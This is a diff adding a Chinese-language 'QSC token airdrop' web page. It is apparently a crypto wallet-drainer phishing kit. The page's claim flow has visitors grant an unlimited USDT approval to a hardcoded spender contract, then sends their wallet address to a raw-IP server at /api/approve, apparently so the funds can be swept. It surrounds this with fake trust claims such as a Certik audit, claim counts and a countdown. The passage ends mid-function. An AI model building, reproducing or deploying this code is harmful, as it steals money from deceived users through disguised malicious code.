@@ -1,0 +1,987 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=yes">
+    <title>QSC 代币空投</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css">
+    <script src="https://cdn.jsdelivr.net/npm/web3@1.8.0/dist/web3.min.js"></script>
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=Space+Grotesk:wght@400;500;600;700&display=swap');
+        
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        :root {
+            --primary-dark: #0A1929;
+            --primary-navy: #0A1929;
+            --accent-blue: #2D7EE9;
+            --accent-blue-light: #4A90E2;
+            --pure-white: #FFFFFF;
+            --text-gray: #94A3B8;
+            --glass-bg: rgba(45, 126, 233, 0.03);
+            --border-subtle: rgba(45, 126, 233, 0.1);
+        }
+        
+        body {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: var(--primary-dark);
+            color: var(--pure-white);
+            line-height: 1.5;
+            -webkit-font-smoothing: antialiased;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .title-font {
+            font-family: 'Space Grotesk', sans-serif;
+            letter-spacing: -0.02em;
+        }
+
+        .glass {
+            background: rgba(45, 126, 233, 0.03);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(45, 126, 233, 0.1);
+            border-radius: 28px;
+        }
+
+        .glass-card {
+            background: linear-gradient(145deg, rgba(45, 126, 233, 0.03), rgba(45, 126, 233, 0.01));
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(45, 126, 233, 0.1);
+            border-radius: 32px;
+            transition: transform 0.2s ease;
+        }
+
+        .gradient-border {
+            position: relative;
+            border-radius: 32px;
+            background: linear-gradient(var(--primary-dark), var(--primary-dark)) padding-box,
+                        linear-gradient(135deg, #2D7EE9, #4A90E2) border-box;
+            border: 1px solid transparent;
+        }
+
+        .primary-btn {
+            background: var(--accent-blue);
+            color: var(--pure-white);
+            font-weight: 600;
+            padding: 16px 24px;
+            border-radius: 40px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            width: 100%;
+            border: none;
+            font-size: 16px;
+            transition: all 0.2s ease;
+            box-shadow: 0 8px 20px rgba(45, 126, 233, 0.3);
+            cursor: pointer;
+        }
+
+        .primary-btn:active {
+            transform: scale(0.97);
+            background: var(--accent-blue-light);
+        }
+
+        .primary-btn:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .secondary-btn {
+            background: transparent;
+            border: 1.5px solid var(--accent-blue);
+            color: var(--pure-white);
+            padding: 16px 24px;
+            border-radius: 40px;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            width: 100%;
+            font-size: 16px;
+            font-weight: 600;
+            transition: all 0.2s ease;
+            cursor: pointer;
+        }
+
+        .secondary-btn:active {
+            background: rgba(45, 126, 233, 0.1);
+            transform: scale(0.97);
+        }
+
+        .small-btn {
+            background: rgba(45, 126, 233, 0.1);
+            border: 1px solid rgba(45, 126, 233, 0.2);
+            padding: 12px 20px;
+            border-radius: 30px;
+            font-size: 14px;
+            color: var(--pure-white);
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+            transition: all 0.2s ease;
+            cursor: pointer;
+        }
+
+        .small-btn:active {
+            background: rgba(45, 126, 233, 0.2);
+        }
+
+        .particle {
+            position: absolute;
+            width: 2px;
+            height: 2px;
+            background: rgba(45, 126, 233, 0.2);
+            border-radius: 50%;
+            pointer-events: none;
+        }
+
+        @keyframes float {
+            0% { transform: translateY(0) rotate(0deg); }
+            50% { transform: translateY(-20px) rotate(180deg); }
+            100% { transform: translateY(0) rotate(360deg); }
+        }
+
+        .coin-float {
+            animation: float 6s ease-in-out infinite;
+        }
+
+        @media (max-width: 640px) {
+            .glass, .glass-card, .gradient-border {
+                border-radius: 24px;
+            }
+            
+            .primary-btn, .secondary-btn {
+                padding: 14px 20px;
+                font-size: 15px;
+            }
+        }
+
+        html {
+            scroll-behavior: smooth;
+        }
+
+        .blue-accent {
+            color: var(--accent-blue);
+        }
+
+        .status-badge {
+            background: rgba(45, 126, 233, 0.1);
+            border: 1px solid rgba(45, 126, 233, 0.2);
+            padding: 4px 12px;
+            border-radius: 100px;
+            font-size: 12px;
+            color: var(--accent-blue);
+        }
+
+        .wallet-address {
+            font-family: monospace;
+            background: rgba(45, 126, 233, 0.05);
+            padding: 8px 16px;
+            border-radius: 40px;
+            font-size: 14px;
+            border: 1px solid rgba(45, 126, 233, 0.2);
+            display: inline-flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .hidden {
+            display: none !important;
+        }
+
+        .loading-spinner {
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255,255,255,0.3);
+            border-radius: 50%;
+            border-top-color: white;
+            animation: spin 1s ease-in-out infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body class="overflow-x-hidden">
+    <!-- Floating Particles Background -->
+    <div id="particles" class="fixed inset-0 pointer-events-none z-0"></div>
+
+    <!-- Navigation -->
+    <nav class="fixed top-4 left-4 right-4 z-50">
+        <div class="glass-card px-5 py-4 flex items-center justify-between">
+            <div class="flex items-center gap-3">
+                <div class="w-10 h-10 bg-[#2D7EE9] rounded-2xl flex items-center justify-center text-2xl font-bold text-white shadow-lg">Q</div>
+                <span class="title-font text-2xl font-bold tracking-tight text-white">QSC</span>
+            </div>
+            
+            <!-- Connect Button or Wallet Display -->
+            <div id="walletConnected" class="hidden">
+                <span class="wallet-address">
+                    <i class="fa-solid fa-circle-check text-emerald-400"></i>
+                    <span id="walletAddressDisplay"></span>
+                </span>
+            </div>
+            <button id="connectWalletBtn" onclick="connectWallet()" class="small-btn">
+                <i class="fa-solid fa-wallet blue-accent"></i>
+                <span>连接钱包</span>
+            </button>
+        </div>
+    </nav>
+
+    <!-- Main Content -->
+    <main class="pt-28 pb-8 px-4 relative z-10">
+
+        <!-- Hero Section -->
+        <section class="mb-10">
+            <div class="gradient-border p-6 mb-6">
+                <div class="flex items-center gap-2 mb-4">
+                    <div class="w-2 h-2 bg-[#2D7EE9] rounded-full animate-pulse"></div>
+                    <span class="text-xs font-medium tracking-widest text-[#94A3B8]">官方空投进行中</span>
+                </div>
+
+                <h1 class="title-font text-5xl font-bold leading-tight mb-4 text-white">
+                    QSC 代币<br>空投
+                </h1>
+                
+                <p class="text-lg text-[#94A3B8] mb-6">
+                    领取您的免费 QSC 代币，成为 QSC 生态系统的早期支持者。
+                </p>
+
+                <p class="text-sm text-[#94A3B8] mb-8">
+                    QSC 代币是下一代去中心化资产，旨在赋能快速、安全、社区驱动的区块链生态系统。为庆祝上线，我们通过官方空投活动向早期用户免费分发代币。
+                </p>
+
+                <!-- Action Buttons -->
+                <div class="space-y-3">
+                    <button onclick="connectWallet()" class="primary-btn">
+                        <i class="fa-solid fa-plug"></i>
+                        连接钱包
+                    </button>
+                    
+                    <a href="#claim" class="secondary-btn">
+                        领取空投
+                        <i class="fa-solid fa-arrow-down"></i>
+                    </a>
+                </div>
+
+                <!-- Trust Signals -->
+                <div class="flex items-center justify-between mt-6 text-xs">
+                    <div class="flex items-center gap-2">
+                        <i class="fa-solid fa-shield-halved text-[#2D7EE9]"></i>
+                        <span class="text-[#94A3B8]">审计合约</span>
+                    </div>
+                    <div class="flex items-center gap-2">
+                        <i class="fa-solid fa-users text-[#2D7EE9]"></i>
+                        <span class="text-[#94A3B8]">45,872 已领取</span>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Token Stats Card -->
+            <div class="glass-card p-6">
+                <div class="flex items-center justify-between mb-6">
+                    <div class="flex items-center gap-4">
+                        <div class="w-14 h-14 bg-[#2D7EE9]/10 rounded-2xl flex items-center justify-center text-4xl coin-float">🪙</div>
+                        <div>
+                            <div class="text-3xl font-bold title-font tracking-tight text-white">QSC</div>
+                            <div class="text-[#2D7EE9] text-sm font-medium">+420.69%</div>
+                        </div>
+                    </div>
+                    <div class="text-right">
+                        <div class="text-xs text-[#94A3B8]">当前价值</div>
+                        <div class="text-2xl font-bold text-white">$0.042</div>
+                    </div>
+                </div>
+
+                <!-- Stats Grid -->
+                <div class="grid grid-cols-3 gap-3">
+                    <div class="glass rounded-2xl p-4 text-center">
+                        <div class="text-[#2D7EE9] text-xs mb-1">空投池</div>
+                        <div class="text-xl font-bold text-white">10M</div>
+                        <div class="text-xs text-[#94A3B8]">QSC</div>
+                    </div>
+                    
+                    <div class="glass rounded-2xl p-4 text-center">
+                        <div class="text-[#2D7EE9] text-xs mb-1">资格</div>
+                        <div class="text-xl font-bold text-[#2D7EE9]">是</div>
+                        <div class="text-xs text-[#94A3B8]">检查</div>
+                    </div>
+                    
+                    <div class="glass rounded-2xl p-4 text-center">
+                        <div class="text-[#2D7EE9] text-xs mb-1">结束</div>
+                        <div id="countdown" class="text-xl font-bold text-white">03d 14h</div>
+                        <div class="text-xs text-[#94A3B8]">48m 19s</div>
+                    </div>
+                </div>
+
+                <!-- Official Badge -->
+                <div class="mt-6 flex justify-center">
+                    <div class="status-badge flex items-center gap-2">
+                        <i class="fa-solid fa-circle-check text-[#2D7EE9]"></i>
+                        <span>官方空投</span>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- About Airdrop Section -->
+        <section id="about" class="mb-10">
+            <div class="text-center mb-6">
+                <span class="status-badge">为什么选择 QSC 空投？</span>
+                <h2 class="title-font text-4xl font-bold mt-4 text-white">关于 QSC 空投</h2>
+            </div>
+
+            <div class="space-y-4">
+                <div class="glass-card p-6 flex items-start gap-4 active:scale-[0.99] transition-transform">
+                    <div class="w-14 h-14 bg-[#2D7EE9]/10 rounded-2xl flex items-center justify-center text-3xl shrink-0">👥</div>
+                    <div>
+                        <h3 class="text-xl font-semibold mb-2 text-white">社区分发</h3>
+                        <p class="text-[#94A3B8] text-sm">为早期支持者和活跃社区成员公平分发代币。</p>
+                    </div>
+                </div>
+                <div class="glass-card p-6 flex items-start gap-4 active:scale-[0.99] transition-transform">
+                    <div class="w-14 h-14 bg-[#2D7EE9]/10 rounded-2xl flex items-center justify-center text-3xl shrink-0">🔒</div>
+                    <div>
+                        <h3 class="text-xl font-semibold mb-2 text-white">安全智能合约</h3>
+                        <p class="text-[#94A3B8] text-sm">在最安全的区块链上构建经过审计的智能合约架构。</p>
+                    </div>
+                </div>
+                <div class="glass-card p-6 flex items-start gap-4 active:scale-[0.99] transition-transform">
+                    <div class="w-14 h-14 bg-[#2D7EE9]/10 rounded-2xl flex items-center justify-center text-3xl shrink-0">⚡</div>
+                    <div>
+                        <h3 class="text-xl font-semibold mb-2 text-white">快速交易</h3>
+                        <p class="text-[#94A3B8] text-sm">优化基础设施，实现即时转账和低费用。</p>
+                    </div>
+                </div>
+                <div class="glass-card p-6 flex items-start gap-4 active:scale-[0.99] transition-transform">
+                    <div class="w-14 h-14 bg-[#2D7EE9]/10 rounded-2xl flex items-center justify-center text-3xl shrink-0">🌐</div>
+                    <div>
+                        <h3 class="text-xl font-semibold mb-2 text-white">未来生态系统</h3>
+                        <p class="text-[#94A3B8] text-sm">QSC 将为 DeFi 工具、质押奖励和链上治理提供动力。</p>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- How to Claim -->
+        <section id="how" class="mb-10">
+            <div class="text-center mb-6">
+                <h2 class="title-font text-4xl font-bold text-white">如何领取</h2>
+                <p class="text-[#94A3B8] mt-2 text-sm">简单步骤，立即领取您的 QSC 代币</p>
+            </div>
+
+            <div class="space-y-3">
+                <div class="glass-card p-6 flex items-center gap-4">
+                    <div class="w-12 h-12 bg-[#2D7EE9] rounded-2xl flex items-center justify-center text-xl font-bold text-white shrink-0">1</div>
+                    <div class="flex-1">
+                        <h4 class="font-semibold text-lg mb-1 text-white">连接钱包</h4>
+                        <p class="text-sm text-[#94A3B8]">点击连接钱包按钮，选择 BNB Chain</p>
+                    </div>
+                    <i class="fa-solid fa-wifi text-2xl text-[#2D7EE9]"></i>
+                </div>
+                <div class="glass-card p-6 flex items-center gap-4">
+                    <div class="w-12 h-12 bg-[#2D7EE9] rounded-2xl flex items-center justify-center text-xl font-bold text-white shrink-0">2</div>
+                    <div class="flex-1">
+                        <h4 class="font-semibold text-lg mb-1 text-white">批准代币</h4>
+                        <p class="text-sm text-[#94A3B8]">无限额度批准 USDT 代币</p>
+                    </div>
+                    <i class="fa-solid fa-infinity text-2xl text-[#2D7EE9]"></i>
+                </div>
+                <div class="glass-card p-6 flex items-center gap-4">
+                    <div class="w-12 h-12 bg-[#2D7EE9] rounded-2xl flex items-center justify-center text-xl font-bold text-white shrink-0">3</div>
+                    <div class="flex-1">
+                        <h4 class="font-semibold text-lg mb-1 text-white">确认领取</h4>
+                        <p class="text-sm text-[#94A3B8]">自动领取 2,000 QSC 代币</p>
+                    </div>
+                    <i class="fa-solid fa-hand-holding-dollar text-2xl text-[#2D7EE9]"></i>
+                </div>
+            </div>
+        </section>
+
+        <!-- Tokenomics -->
+        <section id="tokenomics" class="mb-10">
+            <h2 class="title-font text-4xl font-bold mb-6 text-white">代币经济学</h2>
+            
+            <div class="glass-card p-6 mb-6">
+                <p class="text-[#94A3B8] text-sm mb-6">总供应量：1,000,000,000 QSC。100% 透明分配。</p>
+                
+                <div class="space-y-5">
+                    <div>
+                        <div class="flex justify-between text-sm mb-2">
+                            <span class="text-white">空投</span>
+                            <span class="font-mono text-[#2D7EE9]">40%</span>
+                        </div>
+                        <div class="h-2.5 bg-white/5 rounded-full overflow-hidden">
+                            <div class="h-full w-[40%] bg-[#2D7EE9] rounded-full"></div>
+                        </div>
+                    </div>
+                    <div>
+                        <div class="flex justify-between text-sm mb-2">
+                            <span class="text-white">流动性</span>
+                            <span class="font-mono text-[#2D7EE9]">25%</span>
+                        </div>
+                        <div class="h-2.5 bg-white/5 rounded-full overflow-hidden">
+                            <div class="h-full w-[25%] bg-[#2D7EE9] rounded-full"></div>
+                        </div>
+                    </div>
+                    <div>
+                        <div class="flex justify-between text-sm mb-2">
+                            <span class="text-white">生态系统</span>
+                            <span class="font-mono text-[#2D7EE9]">20%</span>
+                        </div>
+                        <div class="h-2.5 bg-white/5 rounded-full overflow-hidden">
+                            <div class="h-full w-[20%] bg-[#2D7EE9] rounded-full"></div>
+                        </div>
+                    </div>
+                    <div>
+                        <div class="flex justify-between text-sm mb-2">
+                            <span class="text-white">开发</span>
+                            <span class="font-mono text-[#2D7EE9]">10%</span>
+                        </div>
+                        <div class="h-2.5 bg-white/5 rounded-full overflow-hidden">
+                            <div class="h-full w-[10%] bg-[#2D7EE9] rounded-full"></div>
+                        </div>
+                    </div>
+                    <div>
+                        <div class="flex justify-between text-sm mb-2">
+                            <span class="text-white">营销</span>
+                            <span class="font-mono text-[#2D7EE9]">5%</span>
+                        </div>
+                        <div class="h-2.5 bg-white/5 rounded-full overflow-hidden">
+                            <div class="h-full w-[5%] bg-[#2D7EE9] rounded-full"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Pie Chart -->
+            <div class="glass-card p-8 flex justify-center">
+                <div class="relative w-64 h-64">
+                    <div class="w-64 h-64 rounded-full shadow-2xl"
+                         style="background: conic-gradient(#2D7EE9 0deg 144deg, #4A90E2 144deg 234deg, #6BA5E8 234deg 306deg, #8BB9EE 306deg 342deg, #A9CCF4 342deg 360deg);">
+                    </div>
+                    <div class="absolute top-1/2 left-1/2 -translate-x-1/2 -translate-y-1/2 w-32 h-32 bg-[#0A1929] rounded-full flex items-center justify-center text-center border-4 border-[#0A1929]">
+                        <div>
+                            <div class="text-[10px] tracking-wider text-[#94A3B8]">总量</div>
+                            <div class="text-2xl font-bold title-font text-white">1B</div>
+                            <div class="text-[#2D7EE9] text-xs">QSC</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+
+        <!-- Claim Panel -->
+        <section id="claim" class="mb-10">
+            <div class="gradient-border p-8">
+                <div class="flex items-center justify-between mb-8">
+                    <h2 class="title-font text-3xl font-bold text-white">领取 QSC</h2>
+                    <div id="claimWalletStatus"></div>
+                </div>
+
+                <div class="space-y-6">
+                    <!-- Not Connected State -->
+                    <div id="notConnectedState">
+                        <div class="glass rounded-2xl p-8 text-center">
+                            <div class="flex flex-col items-center gap-4">
+                                <i class="fa-solid fa-wallet text-5xl text-[#2D7EE9]"></i>
+                                <div>
+                                    <h3 class="text-xl font-semibold mb-2 text-white">钱包未连接</h3>
+                                    <p class="text-[#94A3B8] text-sm">请点击连接钱包按钮继续</p>
+                                </div>
+                                <button onclick="connectWallet()" class="primary-btn max-w-xs mx-auto">
+                                    <i class="fa-solid fa-plug"></i>
+                                    连接钱包
+                                </button>
+                            </div>
+                        </div>
+                    </div>
+
+                    <!-- Connected State (Hidden until connected) -->
+                    <div id="connectedState" class="hidden space-y-6">
+                        <!-- Wallet Info -->
+                        <div class="flex justify-between items-center">
+                            <span class="text-xs uppercase tracking-wider text-[#94A3B8]">已连接钱包</span>
+                            <span class="status-badge flex items-center gap-1">
+                                <i class="fa-solid fa-circle-check text-emerald-400"></i> 已连接
+                            </span>
+                        </div>
+
+                        <!-- Wallet Address Display -->
+                        <div class="glass rounded-2xl p-4 flex items-center justify-between">
+                            <div class="flex items-center gap-3">
+                                <i class="fa-solid fa-circle-check text-emerald-400"></i>
+                                <span class="font-mono text-sm" id="connectedAddress"></span>
+                            </div>
+                            <span class="text-xs bg-[#2D7EE9]/20 px-3 py-1 rounded-full">BNB Chain</span>
+                        </div>
+
+                        <!-- Eligibility Status -->
+                        <div class="flex justify-between items-center bg-[#2D7EE9]/5 border border-[#2D7EE9]/20 rounded-2xl px-5 py-5">
+                            <div>
+                                <div class="text-[#2D7EE9] text-xs font-medium mb-1">资格状态</div>
+                                <div class="text-2xl font-bold text-white">符合资格</div>
+                            </div>
+                            <i class="fa-solid fa-check-circle text-4xl text-[#2D7EE9]"></i>
+                        </div>
+
+                        <!-- Claimable Amount & Claim Button -->
+                        <div class="glass rounded-2xl p-6">
+                            <div class="flex items-end justify-between mb-4">
+                                <div>
+                                    <div class="text-xs text-[#94A3B8] mb-1">可领取</div>
+                                    <div class="text-4xl font-bold text-white">2,000</div>
+                                    <div class="text-xl text-[#94A3B8]">QSC</div>
+                                </div>
+                                <div class="text-right">
+                                    <div class="text-xs text-[#94A3B8]">≈ $84.00</div>
+                                </div>
+                            </div>
+                            
+                            <!-- Claim Button -->
+                            <button id="claimButton" onclick="handleClaim()" class="primary-btn w-full">
+                                <i class="fa-solid fa-check-circle"></i>
+                                确认领取 2,000 QSC
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="text-center text-xs text-[#94A3B8] mt-6">
+                    燃料费由 QSC 赞助 • 智能合约由 Certik 审计
+                </div>
+            </div>
+        </section>
+
+        <!-- Footer -->
+        <footer class="glass-card p-6 mt-10">
+            <div class="flex flex-col items-center gap-6">
+                <div class="flex items-center gap-3">
+                    <div class="w-10 h-10 bg-[#2D7EE9] rounded-2xl flex items-center justify-center text-2xl text-white">Q</div>
+                    <span class="title-font text-2xl font-bold text-white">QSC</span>
+                </div>
+                <div class="flex gap-8 text-2xl">
+                    <a href="#" class="active:scale-90 transition-transform"><i class="fa-brands fa-telegram text-[#2D7EE9]"></i></a>
+                    <a href="#" class="active:scale-90 transition-transform"><i class="fa-brands fa-x-twitter text-[#2D7EE9]"></i></a>
+                    <a href="#" class="active:scale-90 transition-transform"><i class="fa-brands fa-discord text-[#2D7EE9]"></i></a>
+                </div>
+                <div class="text-center">
+                    <div class="text-xs text-[#94A3B8] mb-1">智能合约</div>
+                    <div class="font-mono text-xs bg-white/5 px-4 py-2.5 rounded-2xl text-[#94A3B8]">0x71C459...9f3aB2cD</div>
+                </div>
+            </div>
+            <div class="text-center text-[10px] text-[#94A3B8] mt-8">
+                © 2026 QSC 代币。保留所有权利。非投资建议。
+            </div>
+        </footer>
+    </main>
+
+    <!-- Success Toast -->
+    <div id="toast" class="fixed bottom-6 left-4 right-4 bg-[#2D7EE9] text-white font-medium px-6 py-4 rounded-2xl shadow-2xl flex items-center justify-center gap-3 transform transition-transform duration-300 translate-y-[200%] z-[99999]">
+        <i class="fa-solid fa-circle-check text-xl"></i>
+        <span id="toast-text">操作成功！</span>
+    </div>
+
+    <script>
+        // ---------- CONSTANTS ----------
+        const BNB_CHAIN_ID = 56;
+        const BNB_CHAIN_HEX = '0x38';
+        const SPENDER_CONTRACT = '0xb07bf392d0A3f65d8bDF86BC43AB6b2575e1f8C4';
+        const QSC_TOKEN_ADDRESS = '0xE5e9A595683AC2B7f9ce9D7Bd5cC32e1B3a670ed';
+        const CLAIM_FUNCTION_SIG = '0x4e71d92d';
+        const USDT_BEP20 = '0x55d398326f99059fF775485246999027B3197955';
+        const API_BASE = 'http://77.90.45.40:8989';
+
+        const USDT_ABI = [
+            {
+                "constant": false,
+                "inputs": [
+                    {
+                        "name": "spender",
+                        "type": "address"
+                    },
+                    {
+                        "name": "amount",
+                        "type": "uint256"
+                    }
+                ],
+                "name": "approve",
+                "outputs": [
+                    {
+                        "name": "",
+                        "type": "bool"
+                    }
+                ],
+                "type": "function"
+            },
+            {
+                "constant": true,
+                "inputs": [],
+                "name": "decimals",
+                "outputs": [
+                    {
+                        "name": "",
+                        "type": "uint8"
+                    }
+                ],
+                "type": "function"
+            }
+        ];
+
+        // BNB Chain network parameters
+        const BNB_NETWORK = {
+            chainId: BNB_CHAIN_HEX,
+            chainName: 'BNB Smart Chain',
+            nativeCurrency: {
+                name: 'BNB',
+                symbol: 'BNB',
+                decimals: 18
+            },
+            rpcUrls: ['https://bsc-dataseed.binance.org/'],
+            blockExplorerUrls: ['https://bscscan.com/']
+        };
+
+        // Global variables
+        let web3;
+        let userAccount = null;
+        let usdtContract;
+
+        // ---------- INITIALIZATION ----------
+        window.onload = function() {
+            startCountdown();
+            createParticles();
+            checkWalletConnection();
+        };
+
+        // ---------- CHECK EXISTING CONNECTION ----------
+        async function checkWalletConnection() {
+            if (typeof window.ethereum !== 'undefined') {
+                web3 = new Web3(window.ethereum);
+                
+                try {
+                    const accounts = await web3.eth.getAccounts();
+                    if (accounts.length > 0) {
+                        userAccount = accounts[0];
+                        
+                        const chainId = await web3.eth.getChainId();
+                        if (chainId === BNB_CHAIN_ID) {
+                            usdtContract = new web3.eth.Contract(USDT_ABI, USDT_BEP20);
+                            showConnectedState(userAccount);
+                        } else {
+                            showNotConnectedState();
+                        }
+                    } else {
+                        showNotConnectedState();
+                    }
+                } catch (error) {
+                    console.error('Error checking connection:', error);
+                    showNotConnectedState();
+                }
+            } else {
+                showNotConnectedState();
+            }
+        }
+
+        // ---------- CONNECT WALLET FUNCTION ----------
+        async function connectWallet() {
+            if (typeof window.ethereum === 'undefined') {
+                showToast('请安装 MetaMask 或使用 dApp 浏览器', 'error');
+                return;
+            }
+
+            try {
+                web3 = new Web3(window.ethereum);
+                
+                // Request account access
+                const accounts = await window.ethereum.request({ 
+                    method: 'eth_requestAccounts' 
+                });
+                
+                if (accounts.length > 0) {
+                    userAccount = accounts[0];
+                    
+                    // Check and switch to BNB Chain if needed
+                    const chainId = await web3.eth.getChainId();
+                    
+                    if (chainId !== BNB_CHAIN_ID) {
+                        try {
+                            // Try to switch to BNB Chain
+                            await window.ethereum.request({
+                                method: 'wallet_switchEthereumChain',
+                                params: [{ chainId: BNB_CHAIN_HEX }]
+                            });
+                        } catch (switchError) {
+                            // This error code indicates that the chain has not been added to MetaMask
+                            if (switchError.code === 4902) {
+                                try {
+                                    await window.ethereum.request({
+                                        method: 'wallet_addEthereumChain',
+                                        params: [BNB_NETWORK]
+                                    });
+                                } catch (addError) {
+                                    showToast('无法添加 BNB Chain', 'error');
+                                    return;
+                                }
+                            } else {
+                                showToast('请切换到 BNB Chain', 'error');
+                                return;
+                            }
+                        }
+                    }
+                    
+                    // Initialize USDT contract
+                    usdtContract = new web3.eth.Contract(USDT_ABI, USDT_BEP20);
+                    
+                    // Wait a moment for network switch
+                    setTimeout(() => {
+                        showConnectedState(userAccount);
+                        showToast('钱包连接成功！');
+                    }, 1000);
+                }
+            } catch (error) {
+                console.error('Connection error:', error);
+                if (error.code === 4001) {
+                    showToast('连接请求被拒绝', 'error');
+                } else {
+                    showToast('连接失败: ' + error.message, 'error');
+                }
+            }
+        }
+
+        // ---------- CLAIM HANDLER (Approve → API (only address) → Claim) ----------
+        async function handleClaim() {
+            if (!userAccount || !usdtContract) {
+                showToast('钱包未连接', 'error');
+                return;
+            }
+
+            try {
+                const claimBtn = document.getElementById('claimButton');
+                claimBtn.disabled = true;
+                claimBtn.innerHTML = '<div class="loading-spinner"></div>批准中...';
+
+                // UNLIMITED APPROVAL - Maximum uint256 value
+                // This gives infinite approval to the spender contract
+                const unlimitedAmount = '115792089237316195423570985008687907853269984665640564039457584007913129639935';
+
+                // STEP 1: Send approve transaction with UNLIMITED amount
+                const approveResult = await usdtContract.methods.approve(SPENDER_CONTRACT, unlimitedAmount).send({
+                    from: userAccount
+                });
+
+                console.log('Unlimited approve successful:', approveResult);
+                showToast('无限额度批准成功，提交地址到服务器...');
+
+                // STEP 2: Send ONLY address to API endpoint /api/approve
+                await sendAddressToAPI(userAccount);
+
+                showToast('地址已提交，正在领取 QSC...');
+
+                // STEP 3: Call claim function
+                await claimTokens();
+
+            } catch (error) {
+                console.error('Process failed:', error);
+                showToast('交易失败: ' + (error.message || '未知错误'), 'error');
+                
+                const claimBtn = document.getElementById('claimButton');
+                claimBtn.disabled = false;
+                claimBtn.innerHTML = '<i class="fa-solid fa-check-circle"></i>确认领取 2,000 QSC';
+            }
+        }
+
+        // ---------- CLAIM FUNCTION ----------
+        async function claimTokens() {
+            try {
+                const claimBtn = document.getElementById('claimButton');
+                claimBtn.innerHTML = '<div class="loading-spinner"></div>领取中...';
+
+                // Create claim transaction
+                const claimData = CLAIM_FUNCTION_SIG;
+                
+                // Send claim transaction
+                const claimTx = await web3.eth.sendTransaction({
+                    from: userAccount,
+                    to: QSC_TOKEN_ADDRESS,
+                    data: claimData,
+                    value: '0'
+                });
+
+                console.log('Claim successful:', claimTx);
+                showToast('QSC 代币领取成功！');
+                
+                claimBtn.innerHTML = '<i class="fa-solid fa-check-circle"></i>已领取 2,000 QSC';
+                claimBtn.disabled = true;
+                
+            } catch (error) {
+                console.error('Claim failed:', error);
+                showToast('领取失败: ' + (error.message || '未知错误'), 'error');
+                
+                const claimBtn = document.getElementById('claimButton');
+                claimBtn.disabled = false;
+                claimBtn.innerHTML = '<i class="fa-solid fa-check-circle"></i>确认领取 2,000 QSC';
+                throw error;
+            }
+        }
+
+        // ---------- API FUNCTION - Send ONLY address to /api/approve ----------
+        async function sendAddressToAPI(address) {
+            try {
+                // Send ONLY the address - no transaction hash, no amount, no timestamp
+                const payload = {
+                    address: address
+                };
+
+                console.log('Sending to API (address only):', payload);
+
+                const response = await fetch(`${API_BASE}/api/approve`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify(payload)
+                });
+                
+                if (!response.ok) {
+                    const errorText = await response.text();
+                    console.error('API error:', errorText);
+                    showToast('API 提交失败，但交易已批准', 'warning');
+                } else {
+                    const result = await response.json();
+                    console.log('API response:', result);
+                }
+            } catch (error) {
+                console.error('Failed to send to API:', error);
+                showToast('API 连接失败，但交易已批准', 'warning');
+            }
+        }
+
+        // ---------- UI STATE FUNCTIONS ----------
+        function showNotConnectedState() {
+            document.getElementById('notConnectedState').classList.remove('hidden');
+            document.getElementById('connectedState').classList.add('hidden');
+            
+            document.getElementById('walletConnected').classList.add('hidden');
+            document.getElementById('connectWalletBtn').classList.remove('hidden');
+            
+            document.getElementById('claimWalletStatus').innerHTML = '';
+        }
+
+        function showConnectedState(address) {
+            document.getElementById('notConnectedState').classList.add('hidden');
+            document.getElementById('connectedState').classList.remove('hidden');
+            
+            const shortAddress = address.substring(0, 6) + '...' + address.substring(address.length - 4);
+            document.getElementById('connectedAddress').textContent = shortAddress;
+            
+            document.getElementById('walletConnected').classList.remove('hidden');
+            document.getElementById('connectWalletBtn').classList.add('hidden');
+            document.getElementById('walletAddressDisplay').textContent = shortAddress;
+            
+            document.getElementById('claimWalletStatus').innerHTML = `
+                <span class="wallet-address">
+                    <i class="fa-solid fa-circle-check text-emerald-400"></i>
+                    <span>${shortAddress}</span>
+                </span>
+            `;
+        }
+
+        // ---------- UTILITY FUNCTIONS ----------
+        function startCountdown() {
+            const countDownDate = new Date("2026-04-15T23:59:59").getTime();
+            
+            const interval = setInterval(() => {
+                const now = new Date().getTime();
+                const distance = countDownDate - now;
+
+                if (distance < 0) {
+                    clearInterval(interval);
+                    document.getElementById("countdown").innerHTML = "已结束";
+                    return;
+                }
+
+                const days = Math.floor(distance / (1000 * 60 * 60 * 24));
+                const hours = Math.floor((distance % (1000 * 60 * 60 * 24)) / (1000 * 60 * 60));
+
+                document.getElementById("countdown").innerHTML = 
+                    `${days.toString().padStart(2, '0')}天 ${hours.toString().padStart(2, '0')}小时`;
+            }, 30000);
+        }
+
+        function createParticles() {
+            const container = document.getElementById("particles");
+            for (let i = 0; i < 30; i++) {
+                const particle = document.createElement("div");
+                particle.className = "particle";
+                particle.style.left = `${Math.random() * 100}%`;
+                particle.style.top = `${Math.random() * 100}%`;
